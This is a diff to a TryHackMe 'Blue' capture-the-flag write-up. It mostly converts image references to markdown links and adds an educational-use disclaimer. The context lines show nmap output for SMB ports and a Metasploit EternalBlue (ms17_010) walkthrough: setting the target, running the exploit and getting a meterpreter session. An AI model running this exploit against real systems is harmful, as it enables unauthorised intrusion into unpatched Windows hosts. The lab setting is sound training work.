@@ -16,11 +16,10 @@ PORT      STATE SERVICE       VERSION
 139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
 445/tcp   open  microsoft-ds  Windows Server 2012 R2 Datacenter 9600 microsoft-ds
 ```
-see the full result in image : "TryHackMe-Blue-CTF-Room-Write-ups
-/img/scan.png"
+![Nmap Scan Results](img/scan.png)
 ## Step 2 : ENUMERATION
 ### Searching on Web to get known vulnerabilities.
-see the imaage : "TryHackMe-Blue-CTF-Room-Write-ups/img/SearchingForServiceVuln.png"
+![Searching for Vulnerabilities](img/SearchingForServiceVuln.png)
 
 ## Step3 : EXPLOITATION 
 ### Metasploit
@@ -54,7 +53,7 @@ Module options (exploit/windows/smb/ms17_010_eternalblue):
    RHOSTS                          yes       The target host(s), see https://docs.metasploit.com/docs/using-metasploit/basi
                                              cs/using-metasploit.html
 ```
-see image : "TryHackMe-Blue-CTF-Room-Write-ups/img/settheexploit.png"  \
+![Setting the Exploit](img/settheexploit.png)  \
 run command "set rhost <target ip>"
 ```
 msf exploit(windows/smb/ms17_010_eternalblue) > set rhost <target ip>
@@ -62,6 +61,7 @@ rhost => <target ip>
 ```
 run the command "exploit" or "run"  \
 now we get the meterpreter session  \
-see image : "TryHackMe-Blue-CTF-Room-Write-ups/img/Meterpreter.png"  \
-search for the file "flag.txt"
+![Meterpreter Session](img/Meterpreter.png)  \
+search for the file "flag.txt"  \
 
+###"This write-up is for educational purposes only and was performed in an authorized TryHackMe lab environment."
